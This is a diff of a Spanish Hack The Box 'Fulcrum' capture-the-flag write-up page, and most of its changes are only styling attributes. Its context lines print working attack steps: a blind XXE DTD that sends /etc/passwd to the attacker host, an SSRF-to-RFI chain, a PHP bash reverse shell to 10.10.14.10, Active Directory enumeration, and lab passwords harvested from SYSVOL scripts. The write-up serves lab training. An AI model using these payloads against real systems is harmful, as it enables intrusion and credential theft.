@@ -2,7 +2,6 @@
 <html>
   <head>
   <meta charset="utf-8">
-  <script>try{if(sessionStorage.getItem("intro-vista"))document.documentElement.classList.add("sin-intro");sessionStorage.setItem("intro-vista","1")}catch(e){}</script>
   <meta name="viewport" content="width=device-width initial-scale=1" />
   <meta http-equiv="X-UA-Compatible" content="IE=edge">
   <meta name="robots" content="noindex">
@@ -189,7 +188,7 @@ PORT      STATE SERVICE
 <a href="/hackthebox/fulcrum/6.png" target="_blank"><div><p><img src="/hackthebox/fulcrum/6.png"></p></div></a>
 
 <p class="plain-text">Podriamos intentar enviar la respuesta en <code class="language-plaintext highlighter-rouge">json</code> como input y ver si cambia algo</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="json"><div class="highlight"><pre class="highlight">
 <code><span class="p">{</span><span class="az">"Heartbeat"</span><span class="p">:{</span><span class="az">"Ping"</span><span class="p">:</span><span class="ve">"Pong"</span><span class="p">}}</span>
 </code></pre></div></div><br>
 
@@ -197,14 +196,14 @@ PORT      STATE SERVICE
 
 <p class="plain-text">Si se refleja el valor <code class="language-plaintext highlighter-rouge">Pong</code> podriamos intentar cambiarlo por <code class="language-plaintext highlighter-rouge">Ping</code>, sin embargo al hacerlo no funciona y recibimos la misma <code class="language-plaintext highlighter-rouge">respuesta</code> por parte del servidor</p>
 
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="json"><div class="highlight"><pre class="highlight">
 <code><span class="p">{</span><span class="az">"Heartbeat"</span><span class="p">:{</span><span class="az">"Ping"</span><span class="p">:</span><span class="ve">"Ping"</span><span class="p">}}</span>
 </code></pre></div></div><br>
 
 <a href="/hackthebox/fulcrum/9.png" target="_blank"><div><p><img src="/hackthebox/fulcrum/9.png"></p></div></a>
 
 <p class="plain-text">Despues de probar diferentes cosas al cambiar el <code class="language-plaintext highlighter-rouge">json</code> a una data en <code class="language-plaintext highlighter-rouge">xml</code> y enviar <code class="language-plaintext highlighter-rouge">Ping</code> como valor de la etiqueta <code class="language-plaintext highlighter-rouge">Ping</code> esta vez si se representa en la respuesta</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="xml"><div class="highlight"><pre class="highlight">
 <code><span class="p">&lt</span><span class="o">Heartbeat</span><span class="p">>&lt</span><span class="o">Ping</span><span class="p">>Ping&lt/</span><span class="o">Ping</span><span class="p">>&lt/</span><span class="o">Heartbeat</span><span class="p">></span>
 </code></pre></div></div><br>
 
@@ -215,7 +214,7 @@ PORT      STATE SERVICE
 <br><h3 class="post-title">Shell - www-data</h3><br>
 
 <p class="plain-text">Sabemos que nos interpreta <code class="language-plaintext highlighter-rouge">xml</code>, despues de probar varios <code class="language-plaintext highlighter-rouge">XXE</code> no llegamos a nada reflejado en la respuesta, sin embargo podemos explotarlo <code class="language-plaintext highlighter-rouge">blind</code>, para esto en el <code class="language-plaintext highlighter-rouge">DOCTYPE</code> apuntaremos a una direccion con un <code class="language-plaintext highlighter-rouge">dtd</code> que es nuestro servidor</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="xml"><div class="highlight"><pre class="highlight">
 <code><span class="p">&lt!</span><span class="o">DOCTYPE </span><span class="p">replace </span><span class="no">SYSTEM</span><span class="s"> "http://10.10.14.10/pwned.dtd"</span><span class="p">>  
 &lt</span><span class="o">data</span><span class="p">></span><span class="mi">&send;</span><span class="p">&lt/</span><span class="o">data</span><span class="p">></span>
 </code></pre></div></div><br>
@@ -231,7 +230,7 @@ Serving HTTP on 0.0.0.0 port 80 (http://0.0.0.0:80/) ...
 </code></pre></div></div><br>
 
 <p class="plain-text">Ahora crearemos el <code class="language-plaintext highlighter-rouge">pwned.dtd</code>, para inciar definimos una entidad llamada <code class="language-plaintext highlighter-rouge">file</code> la cual valdra el archivo <code class="language-plaintext highlighter-rouge">/etc/passwd</code> en base64 ya que usaremos <code class="language-plaintext highlighter-rouge">wrappers</code> de php, despues de ello definimos una entidad <code class="language-plaintext highlighter-rouge">pwned</code> la cual se encargara de enviar el valor de <code class="language-plaintext highlighter-rouge">file</code> como peticion a nuestro servidor mediante el parametro <code class="language-plaintext highlighter-rouge">?file=</code></p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="xml"><div class="highlight"><pre class="highlight">
 <code><span class="p">&lt!ENTITY % file SYSTEM "php://filter/convert.base64-encode/resource=/etc/passwd">  
 &lt!ENTITY % pwned "&lt!ENTITY send SYSTEM 'http://10.10.14.10/?file=%file;'>">
 %pwned;</span>
@@ -287,7 +286,7 @@ libvirt-dnsmasq:x:114:120:Libvirt Dnsmasq,,,:/var/lib/libvirt/dnsmasq:/usr/sbin/
 </code></pre></div></div><br>
 
 <p class="plain-text">Podemos leer archivos, aunque no podemos cargar el <code class="language-plaintext highlighter-rouge">config</code> de nginx podemos intentar adivinar el nombre del directorio donde esta la web que nos devuelve el <code class="language-plaintext highlighter-rouge">json</code>, al probar con <code class="language-plaintext highlighter-rouge">api</code> logramos cargar el index en <code class="language-plaintext highlighter-rouge">/var/www/api/index.php</code></p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="php"><div class="highlight"><pre class="highlight">
 <code><span class="p">&lt?php
 	</span><span class="no">header</span><span class="p">(</span><span class="s">'Content-Type:application/json;charset=utf-8'</span><span class="p">);
 	</span><span class="no">header</span><span class="p">(</span><span class="s">'Server: Fulcrum-API Beta'</span><span class="p">);
@@ -309,7 +308,7 @@ libvirt-dnsmasq:x:114:120:Libvirt Dnsmasq,,,:/var/lib/libvirt/dnsmasq:/usr/sbin/
 </code></pre></div></div><br>
 
 <p class="plain-text">Tambien podemos cargar el index del puerto <code class="language-plaintext highlighter-rouge">4</code> que se encuentra en <code class="language-plaintext highlighter-rouge">/var/www/uploads/index.php</code>, ahora podemos ver la razon por la que el <code class="language-plaintext highlighter-rouge">LFI</code> no funcionaba y es que si la direccion es diferente a <code class="language-plaintext highlighter-rouge">127.0.0.1</code> no usa include</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="php"><div class="highlight"><pre class="highlight">
 <code><span class="p">&lt?php
 </span><span class="o">if</span><span class="p">($_SERVER[</span><span class="s">'REMOTE_ADDR'</span><span class="p">] </span><span class="o">!= </span><span class="s">"127.0.0.1"</span><span class="p">)
 {
@@ -322,7 +321,7 @@ libvirt-dnsmasq:x:114:120:Libvirt Dnsmasq,,,:/var/lib/libvirt/dnsmasq:/usr/sbin/
 </code></pre></div></div><br>
 
 <p class="plain-text">Sin embargo podemos conseguir un <code class="language-plaintext highlighter-rouge">SSRF</code> ya que si desde el <code class="language-plaintext highlighter-rouge">XXE</code> apuntamos al puerto <code class="language-plaintext highlighter-rouge">4</code> el filtro para que la ip sea <code class="language-plaintext highlighter-rouge">127.0.0.1</code> hara un include de lo que le pasemos, probemos aplicar un <code class="language-plaintext highlighter-rouge">RFI</code> apuntando a un archivo <code class="language-plaintext highlighter-rouge">pwned</code> de nuestro servidor</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="xml"><div class="highlight"><pre class="highlight">
 <code><span class="p">&lt!</span><span class="o">DOCTYPE </span><span class="p">replace </span><span class="no">SYSTEM</span><span class="s"> "http://127.0.0.1:4/?page=http://10.10.14.10/pwned"</span><span class="p">>  </span>
 </code></pre></div></div><br>
 
@@ -337,7 +336,7 @@ Serving HTTP on 0.0.0.0 port 80 (http://0.0.0.0:80/) ...
 </code></pre></div></div><br>
 
 <p class="plain-text">Creamos el archivo <code class="language-plaintext highlighter-rouge">pwned.php</code> el cual mediante <code class="language-plaintext highlighter-rouge">system</code> enviara un simple <code class="language-plaintext highlighter-rouge">ping</code> a nuestro host, al enviar recibimos la petición a <code class="language-plaintext highlighter-rouge">pwned.php</code> y nos llega el <code class="language-plaintext highlighter-rouge">ping</code></p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="php"><div class="highlight"><pre class="highlight">
 <code><span class="p">&lt?php
     </span><span class="no">system</span><span class="p">(</span><span class="s">"ping -c1 10.10.14.10"</span><span class="p">);
 ?></span>
@@ -360,7 +359,7 @@ IP 10.10.14.10 > 10.10.10.62: ICMP echo reply, id 1, seq 1, length 64</span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Ejecutamos comandos, basta con cambiar el ping por una <code class="language-plaintext highlighter-rouge">revshell</code> y es asi como mediante el <code class="language-plaintext highlighter-rouge">SSRF</code> que conseguimos a traves del <code class="language-plaintext highlighter-rouge">XXE</code> conseguimos cargar un archivo php aprovechando un <code class="language-plaintext highlighter-rouge">RFI</code> y conseguimos una shell como <code class="language-plaintext highlighter-rouge">www-data</code></p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="php"><div class="highlight"><pre class="highlight">
 <code><span class="p">&lt?php
     </span><span class="no">system</span><span class="p">(</span><span class="s">"bash -c 'bash -i >& /dev/tcp/10.10.14.10/443 0>&1'"</span><span class="p">);  
 ?></span>
@@ -527,7 +526,7 @@ PS C:\Users\WebUser\Documents></span>
 <br><h3 class="post-title">Shell - btables</h3><br>
 
 <p class="plain-text">Sabemos que corre una pagina <code class="language-plaintext highlighter-rouge">web</code>, en el directorio donde esta se aloja podemos ver un archivo <code class="language-plaintext highlighter-rouge">web.config</code> que contiene las credenciales del usuario <code class="language-plaintext highlighter-rouge">ldap</code></p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\inetpub\wwwroot> </span><span class="am">dir</span><span class="p">
 
     Directory: C:\inetpub\wwwroot
@@ -575,7 +574,7 @@ PS C:\inetpub\wwwroot></span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Vamos a enumerar un poco el dominio a traves de <code class="language-plaintext highlighter-rouge">ldap</code> pero para facilitar la enumeracion subimos el modulo <a href="https://github.com/PowerShellMafia/PowerSploit/blob/master/Recon/PowerView.ps1">PowerView.ps1</a> y lo importamos en powershell</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\ProgramData> </span><span class="am">upload </span><span class="p">PowerView.ps1
 </span><span class="az">
 Info: Uploading PowerView.ps1 to C:\ProgramData\PowerView.ps1  
@@ -589,14 +588,14 @@ PS C:\ProgramData></span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Iniciamos definiendo la credencial de <code class="language-plaintext highlighter-rouge">ldap</code> en un formato que le guste a powershell</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\ProgramData> </span><span class="ve">$SecPassword </span><span class="c1">= </span><span class="am">ConvertTo-SecureString </span><span class="az">'PasswordForSearching123!' </span><span class="c1">-AsPlainText -Force</span><span class="p">
 PS C:\ProgramData> </span><span class="ve">$Cred </span><span class="c1">= </span><span class="am">New-Object </span><span class="p">System.Management.Automation.PSCredential(</span><span class="az">'fulcrum.local\ldap'</span><span class="p">, </span><span class="ve">$SecPassword</span><span class="p">)  
 PS C:\ProgramData></span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Al enumerar a los <code class="language-plaintext highlighter-rouge">usuarios</code> del dominio encontramos algo interesante, y es que el usuario <code class="language-plaintext highlighter-rouge">BTables</code> en el campo <code class="language-plaintext highlighter-rouge">Info</code> tiene lo que parece ser una <code class="language-plaintext highlighter-rouge">contraseña</code></p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\ProgramData> </span><span class="am">Get-DomainUser </span><span class="c1">-Credential </span><span class="ve">$Cred </span><span class="c1">-DomainController </span><span class="p">dc.fulcrum.local | </span><span class="am">Select </span><span class="p">Name</span><span class="c1">,</span><span class="p">Info  
 
 name          Info
@@ -612,7 +611,7 @@ PS C:\ProgramData></span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Listando los <code class="language-plaintext highlighter-rouge">equipos</code> que pertenecen al dominio solo encontramos 2 existentes, <code class="language-plaintext highlighter-rouge">FILE</code> que es un equipo aparte y el otro es el propio <code class="language-plaintext highlighter-rouge">DC</code> o controlador de dominio</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\ProgramData> </span><span class="am">Get-DomainComputer </span><span class="c1">-Credential </span><span class="ve">$Cred </span><span class="c1">-DomainController </span><span class="p">dc.fulcrum.local | </span><span class="am">Select </span><span class="p">DNSHostname  
 
 dnshostname
@@ -624,7 +623,7 @@ PS C:\ProgramData></span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Tenemos la contraseña del usuario <code class="language-plaintext highlighter-rouge">BTables</code>, definimos su credencial y a través de <code class="language-plaintext highlighter-rouge">Invoke-Command</code> podemos ejecutar comandos en <code class="language-plaintext highlighter-rouge">FILE</code> como y leer la <code class="language-plaintext highlighter-rouge">flag</code></p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\ProgramData> </span><span class="ve">$SecPassword </span><span class="c1">= </span><span class="am">ConvertTo-SecureString </span><span class="az">'++FileServerLogon12345++' </span><span class="c1">-AsPlainText -Force</span><span class="p">
 PS C:\ProgramData> </span><span class="ve">$Cred </span><span class="c1">= </span><span class="am">New-Object </span><span class="p">System.Management.Automation.PSCredential(</span><span class="az">'fulcrum.local\BTables'</span><span class="p">, </span><span class="ve">$SecPassword</span><span class="p">)  
 PS C:\ProgramData> </span><span class="am">Invoke-Command </span><span class="c1">-ComputerName </span><span class="p">file.fulcrum.local </span><span class="c1">-Credential </span><span class="ve">$Cred </span><span class="c1">-Command </span><span class="p">{ </span><span class="am">whoami</span><span class="p"> }
@@ -635,7 +634,7 @@ PS C:\ProgramData></span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Sin embargo es un poco incomodo asi que con <code class="language-plaintext highlighter-rouge">chisel</code> crearemos un nuevo <code class="language-plaintext highlighter-rouge">proxy</code> para tener conexion ahora hacia todos los <code class="language-plaintext highlighter-rouge">equipos</code> que pertenecen al dominio</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\ProgramData> </span><span class="am">upload </span><span class="p">chisel.exe
 </span><span class="az">
 Info: Uploading chisel.exe to C:\ProgramData\chisel.exe
@@ -685,7 +684,7 @@ PS C:\Users\BTables\Documents></span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Aunque esto tambien podemos hacerlo desde la powershell de BTables usando <code class="language-plaintext highlighter-rouge">net</code></p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\Users\BTables\Documents> </span><span class="am">net </span><span class="p">use \\dc.fulcrum.local /user:fulcrum.local\BTables ++FileServerLogon12345++  
 The command completed successfully.
 
@@ -706,7 +705,7 @@ PS C:\Users\BTables\Documents></span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Navegando un poco por los directorios del recurso compartido <code class="language-plaintext highlighter-rouge">SYSVOL</code> llegamos a un directorio el cual contiene varios archivos que son scripts <code class="language-plaintext highlighter-rouge">ps1</code> de powershell</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\Users\BTables\Documents> </span><span class="am">dir</span><span class="p"> \\dc.fulcrum.local\SYSVOL
 
     Directory: \\dc.fulcrum.local\SYSVOL
@@ -742,7 +741,7 @@ PS C:\Users\BTables\Documents></span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Cada uno de estos scripts contiene <code class="language-plaintext highlighter-rouge">credenciales</code> de diferentes usuarios del dominio</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\Users\BTables\Documents> </span><span class="am">type </span><span class="p">\\dc.fulcrum.local\SYSVOL\fulcrum.local\Scripts\00034421-648d-4835-9b23-c0d315d71ba3.ps1  
 
 # Map network drive v1.0
@@ -755,13 +754,13 @@ PS C:\Users\BTables\Documents></span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Al buscar una string que contenga el usuario <code class="language-plaintext highlighter-rouge">Administrator</code> esperando poder ver su contraseña en texto plano no encontramos ninguna coindidencia en los scripts</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\Users\BTables\Documents> </span><span class="am">Select-String </span><span class="az">'Administrator' </span><span class="p">\\dc.fulcrum.local\SYSVOL\fulcrum.local\Scripts\*  
 PS C:\Users\BTables\Documents></span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Sin embargo existen mas usuarios por ejemplo <code class="language-plaintext highlighter-rouge">923a</code> que es parte de <code class="language-plaintext highlighter-rouge">Domain Admins</code></p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\Users\BTables\Documents> </span><span class="am">net </span><span class="p">user 923a /domain | </span><span class="am">Select-String </span><span class="p">Group
 
 Local Group Memberships
@@ -771,7 +770,7 @@ PS C:\Users\BTables\Documents></span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Si buscamos por el usuario la string <code class="language-plaintext highlighter-rouge">923a</code> encontramos un archivo donde esta su usuario, este tambien contiene una <code class="language-plaintext highlighter-rouge">contraseña</code> que probablemente sea la suya</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\Users\BTables\Documents> </span><span class="am">Select-String </span><span class="az">'923a' </span><span class="p">\\dc.fulcrum.local\SYSVOL\fulcrum.local\Scripts\*
 
 \\dc.fulcrum.local\SYSVOL\fulcrum.local\Scripts\3807dacb-db2a-4627-b2a3-123d048590e7.ps1:3:$Pass = '@fulcrum_df0923a7ca40_$' | ConvertTo-SecureString -AsPlainText -Force  
